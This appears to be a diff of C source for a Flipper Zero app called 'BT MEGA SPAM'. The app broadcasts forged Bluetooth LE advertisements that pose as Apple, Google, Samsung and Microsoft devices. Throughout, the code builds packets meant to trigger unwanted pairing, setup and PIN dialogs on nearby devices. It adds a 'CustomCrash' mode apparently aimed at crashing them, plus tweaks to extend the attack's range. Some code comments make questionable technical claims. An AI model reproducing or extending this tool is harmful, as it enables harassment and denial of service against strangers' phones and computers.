- * param: 0x03=SIM, 0x04=eSIM, 0x07=iPhone, 0x08=Android */
-static uint8_t build_num_transfer(uint8_t param, uint8_t* out) {
-    /* Apple Quick Start / number transfer advertisement.
-     * Apple ID 0x004C, subtype 0x07 = Continuity Transfer.
-     * Triggers "Set Up New iPhone" / "Move to iPhone" card. */
-    uint8_t mac[6];
-    furi_hal_random_fill_buf(mac, 6);
-    static const uint8_t base[31] = {
-        0x1E, 0xFF, 0x4C, 0x00, 0x07, 0x07,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-    };
-    memcpy(out, base, sizeof(base));
-    out[5]  = 0x07; /* Continuity transfer subtype */
-    out[6]  = param; /* transfer type: iPhone/SIM/eSIM/Android */
-    out[7]  = 0x01; /* transfer ready flag */
-    /* Embed random MAC to make each packet look like a different device */
-    memcpy(&out[8], mac, 6);
-    /* Random session token */
-    furi_hal_random_fill_buf(&out[14], 14);
-    return sizeof(base);
-}
-
-/* Keyboard connection prompt.
- * Triggers "Bluetooth Devices" -> "Magic Keyboard" connect card on iOS/macOS.
- * Uses Apple HID accessory advertisement (subtype 0x52). */
-static uint8_t build_kbd_connect(uint8_t* out) {
-    uint8_t mac[6];
-    furi_hal_random_fill_buf(mac, 6);
-    static const uint8_t base[31] = {
-        0x1E, 0xFF, 0x4C, 0x00, 0x52, 0x01,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-    };
-    memcpy(out, base, sizeof(base));
-    out[5] = 0x01; /* HID connectable */
-    memcpy(&out[6], mac, 6);
-    /* Keyboard class hint */
-    out[12] = 0x40;
-    out[13] = 0x80; /* HID keyboard subclass */
-    furi_hal_random_fill_buf(&out[14], 17);
-    return sizeof(base);
-}
-
-/* Keyboard PIN request.
- * Triggers "Enter pairing code" dialog on the target device. */
-static uint8_t build_kbd_pin(uint8_t* out) {
-    uint8_t mac[6];
-    furi_hal_random_fill_buf(mac, 6);
-    /* Apple HID pairing request - subtype 0x53 */
-    static const uint8_t base[31] = {
-        0x1E, 0xFF, 0x4C, 0x00, 0x53, 0x01,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-    };
-    memcpy(out, base, sizeof(base));
-    out[5] = 0x01; /* pairing request */
-    memcpy(&out[6], mac, 6);
-    out[12] = 0x40;
-    out[13] = 0x80;
-    /* PIN length hint = 6 digits */
-    out[14] = 0x06;
-    furi_hal_random_fill_buf(&out[15], 16);
-    return sizeof(base);
-}
-
+/* Name Flood */
 static uint8_t build_nameflood(uint8_t* out) {
-    const char* n = flood_names[furi_hal_random_get() % COUNT_OF(flood_names)];
+    const char* n = flood_names[rand() % COUNT_OF(flood_names)];
     uint8_t nl = (uint8_t)strlen(n);
     if(nl > 26) nl = 26;
     uint8_t i = 0;
@@ -474,80 +450,74 @@ static uint8_t build_nameflood(uint8_t* out) {
     return i;
 }
 
+/* FindMy */
+static uint8_t build_findmy(uint8_t status, uint8_t* out) {
+    uint8_t i = 0;
+    out[i++] = 0x1E;
+    out[i++] = 0xFF;
+    out[i++] = 0x4C;
+    out[i++] = 0x00;
+    out[i++] = 0x12; /* FindMy subtype */
+    out[i++] = 0x19;
+    out[i++] = 0x10;
+    out[i++] = status;
+    furi_hal_random_fill_buf(&out[i], SPAM_MAX_PACKET - i);
+    return SPAM_MAX_PACKET;
+}
+
 static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
     if(mode_index >= SPAM_MODE_COUNT) mode_index = 0;
     const SpamMode* m = &modes[mode_index];
 
     switch(m->kind) {
-    case ModeKindPair:
-        return build_pair(m->trail ? m->trail : 0x07, m->param, out);
-    case ModeKindNearby:
-        return build_nearby(m->param, m->trail, out);
-    case ModeKindFastPair:
-        return build_fastpair(out);
-    case ModeKindEasySetup:
-        return build_easysetup(m->param, out);
-    case ModeKindSwiftPair:
-        return build_swiftpair(out);
-    case ModeKindFindMy:
-        return build_findmy(m->param, out);
-    case ModeKindNameFlood:
-        return build_nameflood(out);
-    case ModeKindAirdrop:
-        return build_airdrop(m->param, out);
-    case ModeKindHandoff:
+    case ModeProximityPair:
+        return build_proximity_pair(m->param, m->flags, out);
+    case ModeNearbyAction:
+        return build_nearby_action((uint8_t)m->param, m->flags, out);
+    case ModeNearbyInfo:
+        return build_nearby_info(out);
+    case ModeAirDrop:
+        return build_airdrop(out);
+    case ModeHandoff:
         return build_handoff(out);
-    case ModeKindHomePod:
-        return build_homepod(m->param, out);
-    case ModeKindVisionPro:
-        return build_vision_pro(m->param, m->trail, out);
-    case ModeKindAppleWatch:
-        return build_apple_watch(m->param, out);
-    case ModeKindAppleTV:
-        return build_apple_tv(m->param, m->trail, out);
-    case ModeKindAirTag:
-        return build_airtag(m->param, out);
-    case ModeKindKeyboard:
-        return build_hid_device(0x80, out);
-    case ModeKindMagicMouse:
-        return build_hid_device(0x81, out);
-    case ModeKindTrackpad:
-        return build_hid_device(0x82, out);
-    case ModeKindCarPlay:
-        return build_carplay(out);
-    case ModeKindAirplay:
-        return build_airplay(out);
-    case ModeKindNumTransfer:
-    case ModeKindNumTransferAndroid:
-        return build_num_transfer(m->param, out);
-    case ModeKindKbdConnect:
-        return build_kbd_connect(out);
-    case ModeKindKbdPin:
-        return build_kbd_pin(out);
-    case ModeKindSink:
+    case ModeAirplayTarget:
+        return build_airplay_target(out);
+    case ModeTethering:
+        return build_tethering(out);
+    case ModeCustomCrash:
+        return build_custom_crash((uint8_t)m->param, m->flags, out);
+    case ModeFastPair:
+        return build_fastpair(out);
+    case ModeEasySetup:
+        return build_easysetup((uint8_t)m->param, out);
+    case ModeSwiftPair:
+        return build_swiftpair(out);
+    case ModeNameFlood:
+        return build_nameflood(out);
+    case ModeFindMy:
+        return build_findmy((uint8_t)m->param, out);
+    case ModeSink:
     default: {
-        /* Pick a random mode excluding SINK itself */
-        uint8_t pick = 1 + (uint8_t)(furi_hal_random_get() % (SPAM_MODE_COUNT - 1));
+        uint8_t pick = 1 + (uint8_t)(rand() % (SPAM_MODE_COUNT - 1));
         return payload_build(pick, out);
     }
     }
 }
 
+/* Hold time: how long to keep same packet before regenerating MAC.
+ * PP and NearbyAction: short hold, random MAC only at start for range.
+ * Others: regenerate each cycle for variety. */
 static uint16_t mode_hold_ms(uint8_t mode_index) {
     switch(modes[mode_index].kind) {
-    case ModeKindAirdrop:   return HOLD_AIRDROP;
-    case ModeKindNearby:    return HOLD_NEARBY;
-    case ModeKindPair:      return HOLD_PAIR;
-    case ModeKindHandoff:   return HOLD_HANDOFF;
-    case ModeKindFindMy:
-    case ModeKindAirTag:    return HOLD_FINDMY;
-    case ModeKindNameFlood: return HOLD_NAMEFLOOD;
-    case ModeKindNumTransfer:
-    case ModeKindNumTransferAndroid: return HOLD_HANDOFF;
-    case ModeKindKbdConnect:
-    case ModeKindKbdPin:    return HOLD_PAIR;
-    case ModeKindSink:      return HOLD_SINK;
-    default:                return HOLD_PAIR;
+    case ModeProximityPair:  return 800;
+    case ModeNearbyAction:   return 700;
+    case ModeCustomCrash:    return 600;
+    case ModeAirDrop:        return 500;
+    case ModeHandoff:        return 500;
+    case ModeTethering:      return 400;
+    case ModeAirplayTarget:  return 400;
+    case ModeNearbyInfo:     return 600;
+    default:                 return 300;
     }
 }
 
@@ -626,7 +596,7 @@ static void draw_battery(Canvas* canvas, uint8_t pct) {
 static void draw_bars(Canvas* canvas, uint8_t x, uint8_t y, uint8_t level) {
     for(uint8_t i = 0; i < INTENSITY_COUNT; i++) {
         uint8_t h = 3 + i * 2;
-        if(i < level + 1) {
+        if(i <= level) {
             canvas_draw_box(canvas, x + i * 4, y - h, 3, h);
         } else {
             canvas_draw_frame(canvas, x + i * 4, y - h, 3, h);
@@ -657,19 +627,13 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     canvas_draw_box(canvas, 0, 0, 128, 12);
     canvas_set_color(canvas, ColorWhite);
     canvas_set_font(canvas, FontSecondary);
-    canvas_draw_str(canvas, 3, 10, "BT MEGA SPAM v2");
+    canvas_draw_str(canvas, 3, 10, "BT MEGA SPAM v3");
     draw_battery(canvas, furi_hal_power_get_pct());
     canvas_set_color(canvas, ColorBlack);
 
     if(running) draw_waves(canvas, 16, 26, phase);
     draw_bt_rune(canvas, 16, 26);
-    if(running) {
-        canvas_draw_disc(canvas, 16, 26, 2);
-    } else {
-        canvas_invert_color(canvas);
-        canvas_draw_disc(canvas, 16, 26, 2);
-        canvas_invert_color(canvas);
-    }
+    canvas_draw_disc(canvas, 16, 26, 2);
 
     draw_text_fit(canvas, 32, 23, modes[mode].name, 78, FontPrimary);
 
@@ -708,8 +672,7 @@ static void draw_callback(Canvas* canvas, void* ctx) {
 
 static void make_random_address(uint8_t* addr) {
     furi_hal_random_fill_buf(addr, 6);
-    /* Static random address: top two bits set to 11 */
-    addr[5] |= 0xC0;
+    addr[5] |= 0xC0; /* static random */
 }
 
 static bool beacon_send(GapExtraBeaconConfig* cfg, const uint8_t* packet, uint8_t len) {
@@ -729,10 +692,14 @@ static int32_t spam_thread(void* ctx) {
     SpamApp* app = ctx;
     uint8_t packet[SPAM_MAX_PACKET];
     GapExtraBeaconConfig cfg = app->base_config;
-    uint8_t  len      = 0;
+    uint8_t  len        = 0;
     uint32_t rebuild_at = 0;
-    bool     built    = false;
-    uint32_t fails    = 0;
+    bool     built      = false;
+    uint32_t fails      = 0;
+
+    /* For long-range modes (PP, NA, Crash): keep same MAC for entire session
+     * to maximize range. Random MAC only resets on mode change. */
+    bool mac_locked = false;
 
     while(app->running) {
         uint8_t intensity = app->intensity;
@@ -746,17 +713,29 @@ static int32_t spam_thread(void* ctx) {
         if(mode >= SPAM_MODE_COUNT) mode = 0;
         if(power >= POWER_COUNT)    power = 0;
 
-        cfg.adv_power_level    = powers[power].level;
-        cfg.min_adv_interval_ms = 20;
-        cfg.max_adv_interval_ms = 20;
+        cfg.adv_power_level     = powers[power].level;
+        cfg.min_adv_interval_ms = gap;
+        cfg.max_adv_interval_ms = (uint16_t)(gap * 1.5);
+        if(cfg.max_adv_interval_ms > 65535) cfg.max_adv_interval_ms = 65535;
 
         uint32_t now = furi_get_tick();
 
-        /* Rebuild packet: random MAC each hold-window for Apple targets,
-           fresh payload for sink mode */
-        bool is_sink = (modes[mode].kind == ModeKindSink);
-        if(!built || now >= rebuild_at || is_sink) {
-            make_random_address(cfg.address);
+        /* Determine if this mode benefits from MAC lock (long range) */
+        ModeKind kind = modes[mode].kind;
+        bool long_range = (kind == ModeProximityPair ||
+                           kind == ModeNearbyAction ||
+                           kind == ModeCustomCrash ||
+                           kind == ModeAirDrop ||
+                           kind == ModeHandoff ||
+                           kind == ModeNearbyInfo);
+
+        if(!built || now >= rebuild_at) {
+            if(long_range && mac_locked) {
+                /* Keep existing MAC for max range */
+            } else {
+                make_random_address(cfg.address);
+                mac_locked = long_range;
+            }
             len = payload_build(mode, packet);
             built      = true;
             rebuild_at = now + mode_hold_ms(mode);
@@ -771,12 +750,12 @@ static int32_t spam_thread(void* ctx) {
             fails++;
             if(fails > 10) {
                 furi_delay_ms(30);
-                fails = 0;
-                built = false;
+                fails     = 0;
+                built     = false;
+                mac_locked = false;
             }
         }
 
-        /* Wait for the inter-packet gap, wake immediately if stopped */
         furi_thread_flags_wait(1, FuriFlagWaitAny, gap);
         furi_hal_bt_extra_beacon_stop();
     }
@@ -913,7 +892,6 @@ static void anim_timer_callback(void* ctx) {
 int32_t bt_mega_spam_app(void* p) {
     UNUSED(p);
 
-    /* Save previous beacon state */
     GapExtraBeaconConfig prev_cfg;
     const GapExtraBeaconConfig* prev_ptr = furi_hal_bt_extra_beacon_get_config();
     if(prev_ptr) memcpy(&prev_cfg, prev_ptr, sizeof(prev_cfg));
@@ -928,15 +906,16 @@ int32_t bt_mega_spam_app(void* p) {
 
     app->radio_ok = furi_hal_bt_is_alive();
 
+    /* Public address type = max range, no ESP32 needed */
     app->base_config.adv_channel_map    = GapAdvChannelMapAll;
     app->base_config.adv_power_level   = GapAdvPowerLevel_6dBm;
-    app->base_config.address_type      = GapAddressTypeRandom;
+    app->base_config.address_type      = GapAddressTypePublic;
     app->base_config.min_adv_interval_ms = 20;
-    app->base_config.max_adv_interval_ms = 20;
+    app->base_config.max_adv_interval_ms = 30;
     make_random_address(app->base_config.address);
 
     app->power     = 0;
-    app->intensity = 3; /* TURBO by default */
+    app->intensity = 3; /* TURBO */
     app->mode      = 1;
 
     app->notification = furi_record_open(RECORD_NOTIFICATION);
